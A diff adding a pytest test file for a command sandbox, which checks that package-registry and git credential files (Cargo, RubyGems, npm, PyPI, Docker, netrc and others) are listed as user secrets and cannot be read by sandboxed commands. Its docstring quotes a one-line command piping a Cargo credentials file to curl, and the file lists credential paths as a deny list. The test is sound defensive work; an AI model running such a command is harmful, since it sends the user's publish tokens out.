@@ -1,0 +1,50 @@
+"""v0.1.66 (#1104's max review, on v0.1.65 today): publish tokens a sandboxed command could read and send. A read
+command can already reach an `unknown` host, so `cat ~/.cargo/credentials.toml | curl -d @- …` needed no card; and
+with unread commands online, `cargo publish` and `gem push` would publish as the user. Each is closed in the commands
+profile now, as `.npmrc`, `.pypirc`, `.docker/config.json` and `.netrc` were."""
+from __future__ import annotations
+
+import os
+import sys
+from pathlib import Path
+
+import pytest
+
+from server.services import command_sandbox, terminal_exec
+
+NEW = (".cargo/credentials", ".cargo/credentials.toml", ".gem/credentials", ".config/git/credentials",
+       ".pub-cache/credentials.json", ".terraform.d/credentials.tfrc.json", ".config/glab-cli/config.yml",
+       ".config/hub")
+ALREADY = (".npmrc", ".pypirc", ".docker/config.json", ".netrc")
+STAND_IN = "zz-stand-in-token"
+
+
+@pytest.fixture
+def home(tmp_path, monkeypatch) -> Path:
+    folder = Path(os.path.realpath(tmp_path)) / "home"
+    for name in (*NEW, *ALREADY):
+        (folder / name).parent.mkdir(parents=True, exist_ok=True)
+        (folder / name).write_text(f"{STAND_IN}\n")
+    monkeypatch.setenv("HOME", str(folder))
+    return folder
+
+
+def test_each_is_in_the_users_secrets(home):
+    secrets = command_sandbox.user_secrets()
+    for name in (*NEW, *ALREADY):
+        path = command_sandbox._real(home / name)
+        assert any(path == s or s in path.parents for s in secrets), name
+
+
+@pytest.mark.macos
+@pytest.mark.skipif(sys.platform != "darwin" or not command_sandbox.available(), reason="seatbelt is macOS-only")
+async def test_a_sandboxed_command_cant_read_any_of_them(home, tmp_path):
+    work = tmp_path / "work"
+    work.mkdir()
+    for name in (*NEW, *ALREADY):
+        result = await terminal_exec.run(f"cat {home / name}", cwd=work, sandbox=True, offline=True, timeout_s=30)
+        assert STAND_IN not in result["stdout"] and result["exit_code"] != 0, (name, result)
+    control = home / "zz-not-a-secret"
+    control.write_text(f"{STAND_IN}\n")
+    assert STAND_IN in (await terminal_exec.run(f"cat {control}", cwd=work, sandbox=True, offline=True,
+                                                timeout_s=30))["stdout"]
